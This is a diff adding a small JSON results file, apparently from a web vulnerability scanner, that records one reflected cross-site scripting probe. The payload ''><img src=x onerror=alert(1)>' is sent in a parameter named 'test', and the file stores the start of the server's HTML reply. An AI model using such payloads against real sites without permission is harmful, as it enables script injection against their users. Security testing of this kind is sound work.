@@ -1,0 +1,7 @@
+[
+    {
+        "parametro": "test",
+        "payload": "'><img src=x onerror=alert(1)>",
+        "respuesta": "<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\"\n\"http://www.w3.org/TR/html4/loose.dtd\">\n<html><!-- InstanceBegin template=\"/Templates/main_dynamic_template.dwt.php\" codeOutsideHTMLIsLoc"
+    }
+]
